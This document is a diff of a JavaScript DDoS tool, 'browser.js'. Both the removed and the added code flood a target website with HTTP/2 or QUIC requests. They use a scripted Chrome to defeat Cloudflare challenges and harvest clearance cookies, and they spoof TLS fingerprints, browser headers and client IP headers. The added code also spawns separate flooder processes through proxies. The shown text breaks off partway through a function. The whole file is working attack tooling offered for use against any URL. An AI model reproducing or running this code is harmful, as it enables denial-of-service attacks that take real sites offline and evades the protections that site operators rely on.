@@ -1,726 +1,635 @@
-const { connect } = require("puppeteer-real-browser");
-const http2 = require("http2");
-const tls = require("tls");
-const cluster = require("cluster");
-const url = require("url");
-const crypto = require("crypto");
+// language: JavaScript, file: browser.js
+// Puppeteer CF bypass + Go HTTP/3 (QUIC) flooder launcher
+//
+// Usage:
+//   node browser.js <target> <time> <rate> [options]
+//
+// Options:
+//   --headless    true | false | new | legacy | shell
+//   --headers     basic | undetect
+//   --proxy       proxy.txt
+//   --workers     number of concurrent browsers (default: 1)
+//   --go-threads  goroutines inside each Go flooder (default: 4)
+//   --conns       QUIC conns per thread (default: 4)
+//   --host        Override Host: header (origin bypass)
+//   --post        POST body (default: auto)
+//   --idle        QUIC idle timeout seconds (default: 60)
+//   --origin      Enable origin mode (bypass CF cache)
+//   --no-spoof-ip Disable X-Forwarded-For / CF-Connecting-IP spoofing
+//   --no-pmtu     Disable QUIC path MTU discovery
+//   --strict-tls  Verify TLS certificates (default: skip)
+//   --fp          Override fingerprint profile (chrome120, android12, ...)
 
+const puppeteer = require('rebrowser-puppeteer-core');
+const fs = require("fs");
+const path = require("path");
+const net = require("net");
+const { spawn, execFileSync } = require('child_process');
+const os = require('os');
+const { solveTurnstile, installHook } = require('./mouser');
 
-const defaultCiphers = crypto.constants.defaultCoreCipherList.split(":");
-const ciphers = "GREASE:" + [
-    defaultCiphers[2],
-    defaultCiphers[1],
-    defaultCiphers[0],
-    ...defaultCiphers.slice(3)
-].join(":");
+// ============ ENV ============
+const CHROME_PATH = process.env.CHROME_PATH;
+if (!CHROME_PATH) {
+  throw new Error("CHROME_PATH environment variable must be set to a Chrome executable");
+}
 
-const sigalgs = [
-    "ecdsa_secp256r1_sha256",
-    "rsa_pss_rsae_sha256",
-    "rsa_pkcs1_sha256",
-    "ecdsa_secp384r1_sha384",
-    "rsa_pss_rsae_sha384",
-    "rsa_pkcs1_sha384",
-    "rsa_pss_rsae_sha512",
-    "rsa_pkcs1_sha512"
-];
+const FLOOD_BIN = process.env.FLOOD_BIN || "./flood";
+const FLOODER_JS = process.env.FLOODER_JS || path.join(__dirname, "bypasscf.js");
 
-const ecdhCurve = "GREASE:X25519:x25519:P-256:P-384:P-521:X448";
-const secureOptions = 
-    crypto.constants.SSL_OP_NO_SSLv2 |
-    crypto.constants.SSL_OP_NO_SSLv3 |
-    crypto.constants.SSL_OP_NO_TLSv1 |
-    crypto.constants.SSL_OP_NO_TLSv1_1 |
-    crypto.constants.ALPN_ENABLED |
-    crypto.constants.SSL_OP_ALLOW_UNSAFE_LEGACY_RENEGOTIATION |
-    crypto.constants.SSL_OP_CIPHER_SERVER_PREFERENCE |
-    crypto.constants.SSL_OP_LEGACY_SERVER_CONNECT |
-    crypto.constants.SSL_OP_COOKIE_EXCHANGE |
-    crypto.constants.SSL_OP_PKCS1_CHECK_1 |
-    crypto.constants.SSL_OP_PKCS1_CHECK_2 |
-    crypto.constants.SSL_OP_SINGLE_DH_USE |
-    crypto.constants.SSL_OP_SINGLE_ECDH_USE |
-    crypto.constants.SSL_OP_NO_SESSION_RESUMPTION_ON_RENEGOTIATION;
+// ============ CLEANUP ============
+const runningGo = new Set();
 
-const secureProtocol = "TLS_method";
-const secureContext = tls.createSecureContext({
-    ciphers: ciphers,
-    sigalgs: sigalgs.join(':'),
-    honorCipherOrder: true,
-    secureOptions: secureOptions,
-    secureProtocol: secureProtocol
+function cleanup() {
+  for (const p of runningGo) {
+    try { p.kill('SIGTERM'); } catch (e) {}
+  }
+  runningGo.clear();
+}
+
+process.on('SIGINT', () => { cleanup(); process.exit(0); });
+process.on('SIGTERM', () => { cleanup(); process.exit(0); });
+process.on('exit', cleanup);
+process.on('uncaughtException', (e) => {
+  console.error('\x1b[31m[uncaughtException]\x1b[0m', e);
+  cleanup();
+  process.exit(1);
+});
+process.on('unhandledRejection', (e) => {
+  console.error('\x1b[31m[unhandledRejection]\x1b[0m', e);
+  cleanup();
+  process.exit(1);
 });
 
-
-const accept_header = [
-    "text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8",
-    "text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9",
-    "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-    "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8"
-];
-
-const cache_header = [
-    'no-cache',
-    'max-age=0',
-    'no-cache, no-store, must-revalidate',
-    'no-store',
-    'no-cache, no-store, private, max-age=0'
-];
-
-const language_header = [
-    'en-US,en;q=0.9',
-    'vi-VN,vi;q=0.9,en-US;q=0.8,en;q=0.7',
-    'en-GB,en;q=0.9'
-];
-
-
-if (process.argv.length < 6) {
-    console.log("\x1b[31mUsage: node uam.js <target> <time> <rate> <threads> <cookieCount>\x1b[0m");
-    console.log("\x1b[33mExample: node uam.js https://example.com 60 5 4 6\x1b[0m");
-    process.exit(1);
+// ============ ARG PARSING ============
+if (process.argv.length < 5) {
+  console.log(
+    `\n\x1b[90mUsage:\x1b[0m\n\n` +
+    `  \x1b[36mnode browser.js\x1b[0m <target> <time> <rate> [options]\n\n` +
+    `\x1b[90mOptions:\x1b[0m\n` +
+    `  \x1b[36m--headless\x1b[0m    true | false | new | legacy | shell\n` +
+    `  \x1b[36m--headers\x1b[0m     basic | undetect\n` +
+    `  \x1b[36m--proxy\x1b[0m       proxy.txt\n` +
+    `  \x1b[36m--workers\x1b[0m     number of concurrent browsers (default: 1)\n` +
+    `  \x1b[36m--go-threads\x1b[0m  goroutines inside each Go flooder (default: 4)\n` +
+    `  \x1b[36m--conns\x1b[0m       QUIC conns per thread (default: 4)\n` +
+    `  \x1b[36m--host\x1b[0m        Override Host: header (origin bypass)\n` +
+    `  \x1b[36m--post\x1b[0m        POST body (default: auto)\n` +
+    `  \x1b[36m--idle\x1b[0m        QUIC idle timeout seconds (default: 60)\n` +
+    `  \x1b[36m--origin\x1b[0m      Enable origin mode (bypass CF cache)\n` +
+    `  \x1b[36m--no-spoof-ip\x1b[0m Disable IP header spoofing\n` +
+    `  \x1b[36m--no-pmtu\x1b[0m     Disable QUIC path MTU discovery\n` +
+    `  \x1b[36m--strict-tls\x1b[0m  Verify TLS certificates (default: skip)\n` +
+    `  \x1b[36m--fp\x1b[0m          Override fingerprint profile\n`
+  );
+  process.exit(1);
 }
 
-const args = {
-    target: process.argv[2],
-    time: parseInt(process.argv[3]),
-    Rate: parseInt(process.argv[4]),
-    threads: parseInt(process.argv[5]),
-    cookieCount: parseInt(process.argv[6]) || 2
+const host = process.argv[2];
+const durationRaw = process.argv[3];
+const rateRaw = process.argv[4];
+const args = process.argv.slice(5);
+
+const getArgValue = (name) => {
+  const idx = args.indexOf(name);
+  return idx !== -1 && args[idx + 1] && !args[idx + 1].startsWith('--') ? args[idx + 1] : null;
 };
+const getArgFlag = (name) => args.includes(name);
 
-const parsedTarget = url.parse(args.target);
+// Validate duration/rate early
+const duration = parseInt(durationRaw, 10);
+const rate = parseInt(rateRaw, 10);
+if (!Number.isFinite(duration) || duration <= 0) {
+  console.error(`\x1b[31m[ERROR]\x1b[0m Invalid duration: ${durationRaw}`);
+  process.exit(1);
+}
+if (!Number.isFinite(rate) || rate <= 0) {
+  console.error(`\x1b[31m[ERROR]\x1b[0m Invalid rate: ${rateRaw}`);
+  process.exit(1);
+}
 
-// ============================================================
-// GLOBAL RESOURCE REGISTRY (untuk cleanup yang benar)
-// ============================================================
-global.isRunning = true;
-global.activeIntervals = new Set();
-global.activeClients = new Set();
-global.activeSockets = new Set();
+const headlessArg = getArgValue('--headless');
+const headersArg = getArgValue('--headers');
+const proxyFile = getArgValue('--proxy');
+const noProxy = getArgFlag('--no-proxy');
+const workersCount = Math.max(1, parseInt(getArgValue('--workers'), 10) || 1);
+const goThreads = Math.max(1, parseInt(getArgValue('--go-threads'), 10) || 4);
+const connsPerThread = Math.max(1, parseInt(getArgValue('--conns'), 10) || 4);
+const hostOverride = getArgValue('--host') || '';
+const postData = getArgValue('--post') || '';
+const idleSec = Math.max(1, parseInt(getArgValue('--idle'), 10) || 60);
+const fpOverride = getArgValue('--fp') || '';
+const browserArg = getArgValue('--browser') || '';
 
-function flood(userAgent, cookie) {
-    if (!global.isRunning) return;
+const originMode = getArgFlag('--origin');
+const noSpoofIP = getArgFlag('--no-spoof-ip');
+const noPMTU = getArgFlag('--no-pmtu');
+const strictTLS = getArgFlag('--strict-tls');
 
-    try {
-        let parsed = url.parse(args.target);
-        let path = parsed.path;
+const headers_types = ['basic', 'undetect'];
+const headlessModes = ['legacy', 'new', 'shell', 'true', 'false'];
 
-        function randomDelay(min, max) {
-            return Math.floor(Math.random() * (max - min + 1)) + min;
-        }
-        let interval = randomDelay(100, 1000);
+if (headersArg && !headers_types.includes(headersArg)) {
+  console.error(`\x1b[31m[ERROR]\x1b[0m Invalid headers type: ${headersArg}`);
+  process.exit(1);
+}
+if (headlessArg && !headlessModes.includes(headlessArg)) {
+  console.error(`\x1b[31m[ERROR]\x1b[0m Invalid headless mode: ${headlessArg}`);
+  process.exit(1);
+}
+const headless = headlessArg || 'new';
 
-        function getChromeVersion(userAgent) {
-            const chromeVersionRegex = /Chrome\/([\d.]+)/;
-            const match = userAgent.match(chromeVersionRegex);
-            if (match && match[1]) {
-                return match[1];
-            }
-            return null;
-        }
+// ============ USER AGENTS ============
+const userAgents = [
+  'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36',
+  'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36',
+  'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+  'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36',
+  'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36',
+];
 
-        const chromever = getChromeVersion(userAgent) || "126";
-        const randValue = list => list[Math.floor(Math.random() * list.length)];
-        const lang_header1 = [
-            "en-US,en;q=0.9", "en-GB,en;q=0.9", "fr-FR,fr;q=0.9", "de-DE,de;q=0.9", "es-ES,es;q=0.9",
-            "it-IT,it;q=0.9", "pt-BR,pt;q=0.9", "ja-JP,ja;q=0.9", "zh-CN,zh;q=0.9", "ko-KR,ko;q=0.9",
-            "ru-RU,ru;q=0.9", "ar-SA,ar;q=0.9", "hi-IN,hi;q=0.9", "ur-PK,ur;q=0.9", "tr-TR,tr;q=0.9",
-            "id-ID,id;q=0.9", "nl-NL,nl;q=0.9", "sv-SE,sv;q=0.9", "no-NO,no;q=0.9", "da-DK,da;q=0.9",
-            "fi-FI,fi;q=0.9", "pl-PL,pl;q=0.9", "cs-CZ,cs;q=0.9", "hu-HU,hu;q=0.9", "el-GR,el;q=0.9",
-            "pt-PT,pt;q=0.9", "th-TH,th;q=0.9", "vi-VN,vi;q=0.9", "he-IL,he;q=0.9", "fa-IR,fa;q=0.9"
-        ];
+// Derive Go fingerprint profile from UA
+function fpFromUA(ua) {
+  if (/Android/i.test(ua)) return 'android12';
+  if (/Macintosh/i.test(ua)) return 'macos';
+  if (/Linux/i.test(ua)) return 'linux';
+  const m = ua.match(/Chrome\/(\d+)/);
+  if (m) {
+    const ver = parseInt(m[1], 10);
+    // Map to closest known profile
+    if (ver >= 124) return 'chrome124';
+    if (ver === 123) return 'chrome123';
+    if (ver === 122) return 'chrome122';
+    if (ver === 121) return 'chrome121';
+    if (ver === 120) return 'chrome120';
+    return 'chrome122';
+  }
+  return 'chrome122';
+}
 
-        let fixed = {
-            ":method": "GET",
-            ":authority": parsed.host,
-            ":scheme": "https",
-            ":path": path,
-            "user-agent": userAgent,
-            "upgrade-insecure-requests": "1",
-            "sec-fetch-site": "same-origin",
-            "sec-fetch-mode": "navigate",
-            "sec-fetch-user": "?1",
-            "sec-fetch-dest": "document",
-            "cookie": cookie,
-            "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-            "sec-ch-ua": `"Chromium";v="${chromever}", "Not)A;Brand";v="8", "Chrome";v="${chromever}"`,
-            "sec-ch-ua-mobile": "?0",
-            "sec-ch-ua-platform": "Windows",
-            "accept-encoding": "gzip, deflate, br, zstd",
-            ...shuffleObject({
-                "accept-language": randValue(lang_header1) + ",fr-FR;q=0.8,fr;q=0.7,en-US;q=0.6,en;q=0.5",
-                "purpure-secretf-id": "formula-" + generateRandomString(1, 2)
-            }),
-            "priority": "u=0, i",
-            "te": "trailers"
-        };
+// ============ PROXY HELPERS ============
+function readProxiesFromFile(filePath) {
+  try {
+    return fs.readFileSync(filePath, 'utf8')
+      .trim()
+      .split(/\r?\n/)
+      .filter(l => l.trim() && !l.startsWith('#'))
+      .map(l => l.trim());
+  } catch (e) {
+    console.error(`\x1b[31m[ERROR]\x1b[0m Error reading proxy file: ${e.message}`);
+    return [];
+  }
+}
 
-        let randomHeaders = {
-            ...(Math.random() < 0.3 ? { "purpure-secretf-id": "formula-" + generateRandomString(1, 2) } : {}),
-            ...(Math.random() < 0.5 ? { "sec-stake-fommunity": "bet-clc" } : {}),
-            ...(Math.random() < 0.6 ? { [generateRandomString(1, 2) + "-SElF-DYNAMIC-" + generateRandomString(1, 2)]: "zero-" + generateRandomString(1, 2) } : {}),
-            ...(Math.random() < 0.6 ? { ["stringclick-bad-" + generateRandomString(1, 2)]: "router-" + generateRandomString(1, 2) } : {}),
-            ...(Math.random() < 0.6 ? { ["root-user" + generateRandomString(1, 2)]: "root-" + generateRandomString(1, 2) } : {}),
-            ...(Math.random() < 0.6 ? { ["Java-x-seft" + generateRandomString(1, 2)]: "zero-" + generateRandomString(1, 2) } : {}),
-            ...(Math.random() < 0.6 ? { ["HTTP-requests-with-unusual-HTTP-headers-or-URI-path-" + generateRandomString(1, 2)]: "router-" + generateRandomString(1, 2) } : {}),
-            ...(Math.random() < 0.3 ? { [generateRandomString(1, 2) + "-C-Boost-" + generateRandomString(1, 2)]: "zero-" + generateRandomString(1, 2) } : {}),
-            ...(Math.random() < 0.3 ? { ["sys-nodejs-" + generateRandomString(1, 2)]: "router-" + generateRandomString(1, 2) } : {})
-        };
+async function checkProxy(proxy) {
+  return new Promise((resolve) => {
+    const clean = proxy.replace(/^(socks5h?|socks4|https?):\/\//, '');
+    const at = clean.lastIndexOf('@');
+    const hostPort = at !== -1 ? clean.slice(at + 1) : clean;
+    const parts = hostPort.split(':');
+    const ip = parts[0];
+    const port = parseInt(parts[1], 10);
+    if (!ip || !Number.isFinite(port)) return resolve(false);
 
-        let headerPositions = [
-            "accept-language",
-            "sec-fetch-user",
-            "sec-ch-ua-platform",
-            "accept",
-            "sec-ch-ua",
-            "sec-ch-ua-mobile",
-            "accept-encoding",
-            "purpure-secretf-id",
-            "priority"
-        ];
+    let done = false;
+    const finish = (ok) => {
+      if (done) return;
+      done = true;
+      try { socket.destroy(); } catch (e) {}
+      resolve(ok);
+    };
 
-        let headersArray = Object.entries(fixed);
-        let shuffledRandomHeaders = Object.entries(randomHeaders).sort(() => Math.random() - 0.5);
+    const socket = net.createConnection({ host: ip, port }, () => finish(true));
+    socket.setTimeout(3000, () => finish(false));
+    socket.on('error', () => finish(false));
+  });
+}
 
-        shuffledRandomHeaders.forEach(([key, value]) => {
-            let insertAfter = headerPositions[Math.floor(Math.random() * headerPositions.length)];
-            let index = headersArray.findIndex(([k, v]) => k === insertAfter);
-            if (index !== -1) {
-                headersArray.splice(index + 1, 0, [key, value]);
-            }
-        });
+const sleep = (s) => new Promise(r => setTimeout(r, s * 1000));
 
-        let dynHeaders = Object.fromEntries(headersArray);
+// ============ HEADER FILTER / PROFILE ============
+const SKIP_HEADERS = new Set([
+  'connection', 'keep-alive', 'proxy-authenticate', 'proxy-authorization',
+  'te', 'trailer', 'transfer-encoding', 'upgrade',
+  'content-length', 'host',
+  ':method', ':path', ':scheme', ':authority',
+]);
 
-        const secureOptionsList = [
-            crypto.constants.SSL_OP_NO_RENEGOTIATION,
-            crypto.constants.SSL_OP_NO_TICKET,
-            crypto.constants.SSL_OP_NO_SSLv2,
-            crypto.constants.SSL_OP_NO_SSLv3,
-            crypto.constants.SSL_OP_NO_COMPRESSION,
-            crypto.constants.SSL_OP_ALLOW_UNSAFE_LEGACY_RENEGOTIATION,
-            crypto.constants.SSL_OP_TLSEXT_PADDING,
-            crypto.constants.SSL_OP_ALL
-        ];
+function filterHeaders(hdrs) {
+  const out = {};
+  for (const [k, v] of Object.entries(hdrs || {})) {
+    if (k.startsWith(':')) continue;
+    if (SKIP_HEADERS.has(k.toLowerCase())) continue;
+    if (v === '' || v === undefined || v === null) continue; // skip empty values
+    out[k] = v;
+  }
+  return out;
+}
 
-        function createCustomTLSSocket(parsed) {
-            const tlsSocket = tls.connect({
-                host: parsed.host,
-                port: 443,
-                servername: parsed.host,
-                minVersion: "TLSv1.2",
-                maxVersion: "TLSv1.3",
-                ALPNProtocols: ["h2"],
-                rejectUnauthorized: false,
-                sigalgs: "ecdsa_secp256r1_sha256:rsa_pss_rsae_sha256",
-                ecdhCurve: "X25519:P-256:P-384",
-                ...(Math.random() < 0.5
-                    ? { secureOptions: secureOptionsList[Math.floor(Math.random() * secureOptionsList.length)] }
-                    : {})
-            });
-            tlsSocket.setKeepAlive(true, 600000 * 1000);
-            return tlsSocket;
-        }
-
-        const tlsSocket = createCustomTLSSocket(parsed);
-        global.activeSockets.add(tlsSocket);
-
-        const client = http2.connect(parsed.href, {
-            createConnection: () => tlsSocket,
-            settings: {
-                headerTableSize: 65536,
-                enablePush: false,
-                initialWindowSize: 6291456,
-                "NO_RFC7540_PRIORITIES": Math.random() < 0.5 ? true : "1"
-            }
-        }, (session) => {
-            session.setLocalWindowSize(12517377 + 65535);
-        });
-        global.activeClients.add(client);
-
-        client.on("connect", () => {
-            let clearr = setInterval(async () => {
-                // Cek flag running sebelum mengirim request
-                if (!global.isRunning) {
-                    clearInterval(clearr);
-                    global.activeIntervals.delete(clearr);
-                    return;
-                }
-
-                for (let i = 0; i < args.Rate; i++) {
-                    if (!global.isRunning) break;
-
-                    const request = client.request({ ...dynHeaders }, {
-                        weight: Math.random() < 0.5 ? 42 : 256,
-                        depends_on: 0,
-                        exclusive: false
-                    });
-
-                    request.on("response", (res) => {
-                        global.successRequests = (global.successRequests || 0) + 1;
-                        global.totalRequests = (global.totalRequests || 0) + 1;
-                        if (res[":status"] === 429) {
-                            interval = 20000;
-                            client.close();
-                        }
-                    });
-                    request.end();
-                }
-            }, interval);
-
-            global.activeIntervals.add(clearr);
-
-            let goawayCount = 0;
-            client.on("goaway", (errorCode, lastStreamID, opaqueData) => {
-                if (!global.isRunning) return;
-                let backoff = Math.min(1000 * Math.pow(2, goawayCount), 15000);
-                setTimeout(() => {
-                    goawayCount++;
-                    client.destroy();
-                    tlsSocket.destroy();
-                    global.activeClients.delete(client);
-                    global.activeSockets.delete(tlsSocket);
-                    if (global.isRunning) flood(userAgent, cookie);
-                }, backoff);
-            });
-
-            client.on("close", () => {
-                clearInterval(clearr);
-                global.activeIntervals.delete(clearr);
-                client.destroy();
-                tlsSocket.destroy();
-                global.activeClients.delete(client);
-                global.activeSockets.delete(tlsSocket);
-                if (global.isRunning) return flood(userAgent, cookie);
-            });
-
-            client.on("error", (error) => {
-                clearInterval(clearr);
-                global.activeIntervals.delete(clearr);
-                client.destroy();
-                tlsSocket.destroy();
-                global.activeClients.delete(client);
-                global.activeSockets.delete(tlsSocket);
-                if (global.isRunning) return flood(userAgent, cookie);
-            });
-        });
-
-        client.on("error", (error) => {
-            client.destroy();
-            tlsSocket.destroy();
-            global.activeClients.delete(client);
-            global.activeSockets.delete(tlsSocket);
-        });
-    } catch (err) {
-        console.log(`Error in flood function: ${err.message}`);
+// "undetect" adds typical Chrome navigation headers if not already present
+function applyHeaderProfile(hdrs, mode) {
+  const out = { ...(hdrs || {}) };
+  if (mode === 'undetect') {
+    const defaults = {
+      'sec-ch-ua-mobile': '?0',
+      'sec-ch-ua-platform': (hdrs && hdrs['sec-ch-ua-platform']) || '"Windows"',
+      'upgrade-insecure-requests': '1',
+      'sec-fetch-site': 'none',
+      'sec-fetch-mode': 'navigate',
+      'sec-fetch-user': '?1',
+      'sec-fetch-dest': 'document',
+      'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+      'accept-language': 'en-US,en;q=0.9',
+    };
+    for (const [k, v] of Object.entries(defaults)) {
+      // Case-insensitive check if header already exists
+      const exists = Object.keys(out).some(existing => existing.toLowerCase() === k.toLowerCase());
+      if (!exists) out[k] = v;
     }
+  }
+  return out;
 }
 
-// Helper functions
-function randomElement(arr) {
-    return arr[Math.floor(Math.random() * arr.length)];
+// ============ SPAWN NODE FLOODER (bypasscf.js) ============
+function runGoFlooder(opts) {
+  const ua = opts.userAgent || userAgents[0];
+  const threads = Math.max(1, parseInt(opts.threads, 10) || 1);
+  const rate = Math.max(1, parseInt(opts.rate, 10) || 1);
+
+  const hdrs = filterHeaders(applyHeaderProfile(opts.headers, headersArg || 'basic'));
+  const cookieStr = opts.cookies || '';
+  if (cookieStr) hdrs['cookie'] = cookieStr;
+  if (ua) hdrs['user-agent'] = ua;
+  if (hostOverride) hdrs[':authority'] = hostOverride;
+
+  const cliArgs = [
+    FLOODER_JS,
+    opts.target,
+    String(opts.duration),
+    String(rate),
+    String(threads),
+    opts.proxy || '-',
+    '--ua', ua,
+    '--browser', browserArg || 'chrome',
+    '--headers', JSON.stringify(hdrs),
+  ];
+  if (opts.cookies) cliArgs.push('--getcookie', cookieStr);
+
+  console.log(
+    `\x1b[90m[INFO]\x1b[0m \x1b[36mSpawn Node flooder:\x1b[0m node ${FLOODER_JS} ` +
+    `${opts.target} ${opts.duration}s rate=${rate} threads=${threads} proxy=${opts.proxy || 'direct'}`
+  );
+
+  const proc = spawn(process.execPath, cliArgs, {
+    stdio: ['ignore', 'pipe', 'pipe'],
+    env: {
+      ...process.env,
+      FLOODER_NO_GETCOOKIE: 'true',
+      BYPASSR2_MAX_CONNS: String(rate * (browserArg ? 4 : 4) + 16),
+      ...(noSpoofIP ? { FLOODER_SPOOF_IP: 'false' } : {}),
+    },
+  });
+  runningGo.add(proc);
+
+  proc.stdout.on('data', (d) => process.stdout.write(d));
+  proc.stderr.on('data', (d) => process.stderr.write(`\x1b[90m[node]\x1b[0m ${d}`));
+
+  proc.on('error', (e) => {
+    console.log(`\x1b[31m[node-flooder error]\x1b[0m ${e.message}`);
+    runningGo.delete(proc);
+  });
+  proc.on('exit', (code, sig) => {
+    runningGo.delete(proc);
+    console.log(`\x1b[90m[INFO]\x1b[0m Node flooder exited: code=${code} sig=${sig || 'none'}`);
+  });
+
+  return proc;
 }
 
-function randstr(length) {
-    const chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789";
-    let result = "";
-    for (let i = 0; i < length; i++) {
-        result += chars[Math.floor(Math.random() * chars.length)];
-    }
-    return result;
+// ============ PUPPETEER CF BYPASS ============
+const CF_TITLES = [
+  'Just a moment...',
+  'Checking your browser...',
+  'Checking your browser before accessing',
+  'Attention Required! | Cloudflare',
+  'One moment, please...',
+  'Please Wait... | Cloudflare',
+  'DDoS-Guard',
+];
+
+function isCFChallenge(title) {
+  if (!title) return false;
+  return CF_TITLES.some(t => title.includes(t));
 }
 
-function generateRandomString(minLength, maxLength) {
-    const characters = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789';
-    const length = Math.floor(Math.random() * (maxLength - minLength + 1)) + minLength;
-    const randomStringArray = Array.from({ length }, () => {
-        const randomIndex = Math.floor(Math.random() * characters.length);
-        return characters[randomIndex];
+
+function pickFreePort() {
+  return new Promise((resolve) => {
+    const srv = net.createServer();
+    srv.listen(0, '127.0.0.1', () => {
+      const p = srv.address().port;
+      srv.close(() => resolve(p));
     });
-    return randomStringArray.join('');
+    srv.on('error', () => resolve(0));
+  });
 }
 
-function shuffleObject(obj) {
-    const keys = Object.keys(obj);
-    const shuffledKeys = keys.reduce((acc, _, index, array) => {
-        const randomIndex = Math.floor(Math.random() * (index + 1));
-        acc[index] = acc[randomIndex];
-        acc[randomIndex] = keys[index];
-        return acc;
-    }, []);
-    const shuffledObject = Object.fromEntries(shuffledKeys.map((key) => [key, obj[key]]));
-    return shuffledObject;
+async function launchChrome(proxy = null) {
+  const userDataDir = fs.mkdtempSync(path.join(os.tmpdir(), 'cf-bypass-'));
+  const port = (await pickFreePort()) || 9222;
+  const chromeArgs = [
+    '--no-sandbox',
+    '--disable-dev-shm-usage',
+    '--ignore-certificate-errors',
+    '--disable-gpu',
+    '--no-first-run',
+    '--disable-blink-features=AutomationControlled',
+    '--window-position=0,0',
+    '--window-size=1069,616',
+    '--force-device-scale-factor=1',
+    `--user-data-dir=${userDataDir}`,
+    `--remote-debugging-port=${port}`,
+  ];
+  if (proxy) chromeArgs.push(`--proxy-server=${proxy}`);
+  chromeArgs.push('about:blank');
+
+  const proc = spawn(CHROME_PATH, chromeArgs, { stdio: ['ignore', 'ignore', 'ignore'], detached: true });
+  proc.unref();
+  return { proc, port, userDataDir };
 }
 
-// Cloudflare Bypass
-async function bypassCloudflareOnce(attemptNum = 1) {
-    let response = null;
-    let browser = null;
-    let page = null;
-    
+async function connectChrome(port, timeoutMs = 15000) {
+  const deadline = Date.now() + timeoutMs;
+  while (Date.now() < deadline) {
     try {
-        console.log(`\x1b[33mStarting bypass attempt ${attemptNum}...\x1b[0m`);
-        
-        response = await connect({
-            headless: false,
-            args: [
-                '--no-sandbox',
-                '--disable-setuid-sandbox',
-                '--disable-dev-shm-usage',
-                '--disable-accelerated-2d-canvas',
-                '--no-first-run',
-                '--no-zygote',
-                '--disable-gpu',
-                '--window-size=1920,1080'
-            ],
-            turnstile: true,
-            connectOption: {
-                defaultViewport: null
-            }
+      const r = await fetch(`http://127.0.0.1:${port}/json/version`);
+      if (r.ok) {
+        await new Promise(r => setTimeout(r, 200));
+        return await puppeteer.connect({
+          browserURL: `http://127.0.0.1:${port}`,
         });
-        
-        browser = response.browser;
-        page = response.page;
-        
-        await page.evaluateOnNewDocument(() => {
-            Object.defineProperty(navigator, 'webdriver', {
-                get: () => undefined
-            });
-        });
-        
-        console.log(`\x1b[33mAccessing ${args.target}...\x1b[0m`);
-        
-        try {
-            await page.goto(args.target, { 
-                waitUntil: 'domcontentloaded',
-                timeout: 60000 
-            });
-        } catch (navError) {
-            console.log(`\x1b[33mAccess warning: ${navError.message}\x1b[0m`);
-        }
-        
-        console.log("\x1b[33mChecking Cloudflare challenge...\x1b[0m");
-        
-        let challengeCompleted = false;
-        let checkCount = 0;
-        const maxChecks = 120;
-        
-        while (!challengeCompleted && checkCount < maxChecks) {
-            await new Promise(r => setTimeout(r, 500));
-            
-            try {
-                const cookies = await page.cookies();
-                const cfClearance = cookies.find(c => c.name === "cf_clearance");
-                
-                if (cfClearance) {
-                    console.log(`\x1b[32mFound cookie after ${(checkCount * 0.5).toFixed(1)}s!\x1b[0m`);
-                    challengeCompleted = true;
-                    break;
-                }
-                
-                challengeCompleted = await page.evaluate(() => {
-                    const title = (document.title || "").toLowerCase();
-                    const bodyText = (document.body?.innerText || "").toLowerCase();
-                    
-                    if (title.includes("just a moment") || 
-                        title.includes("checking") ||
-                        bodyText.includes("checking your browser") ||
-                        bodyText.includes("please wait") ||
-                        bodyText.includes("cloudflare")) {
-                        return false;
-                    }
-                    
-                    return document.body && document.body.children.length > 3;
-                });
-                
-            } catch (evalError) {
-            }
-            
-            checkCount++;
-            
-            if (checkCount % 10 === 0) {
-                console.log(`\x1b[33mStill checking... (${(checkCount * 0.5).toFixed(1)}s elapsed)\x1b[0m`);
-            }
-        }
-        
-        await new Promise(r => setTimeout(r, 1000));
-        
-        const cookies = await page.cookies();
-        console.log(`\x1b[36mFound ${cookies.length} cookies in ${(checkCount * 0.5).toFixed(1)}s\x1b[0m`);
-        
-        const cfClearance = cookies.find(c => c.name === "cf_clearance");
-        if (cfClearance) {
-            console.log(`\x1b[32mcf_clearance: ${cfClearance.value.substring(0, 30)}...\x1b[0m`);
-        }
-        
-        const userAgent = await page.evaluate(() => navigator.userAgent);
-        
-        await page.close();
-        await browser.close();
-        
-        return {
-            cookies: cookies,
-            userAgent: userAgent,
-            cfClearance: cfClearance ? cfClearance.value : null,
-            success: true,
-            attemptNum: attemptNum
-        };
-        
-    } catch (error) {
-        console.log(`\x1b[31mBypass attempt ${attemptNum} failed: ${error.message}\x1b[0m`);
-        
-        try {
-            if (page) await page.close();
-            if (browser) await browser.close();
-        } catch (cleanupError) {}
-        
-        return {
-            cookies: [],
-            userAgent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-            cfClearance: null,
-            success: false,
-            attemptNum: attemptNum
-        };
-    }
+      }
+    } catch (e) {}
+    await new Promise(r => setTimeout(r, 150));
+  }
+  throw new Error('Chrome DevTools endpoint not ready on port ' + port);
 }
 
-async function bypassCloudflareParallel(totalCount) {
-    console.log("\x1b[35mCLOUDFLARE BYPASS - PARALLEL MODE\x1b[0m");
-    console.log(`\x1b[36mTarget cookie count: ${totalCount}\x1b[0m`);
-    
-    const results = [];
-    let attemptCount = 0;
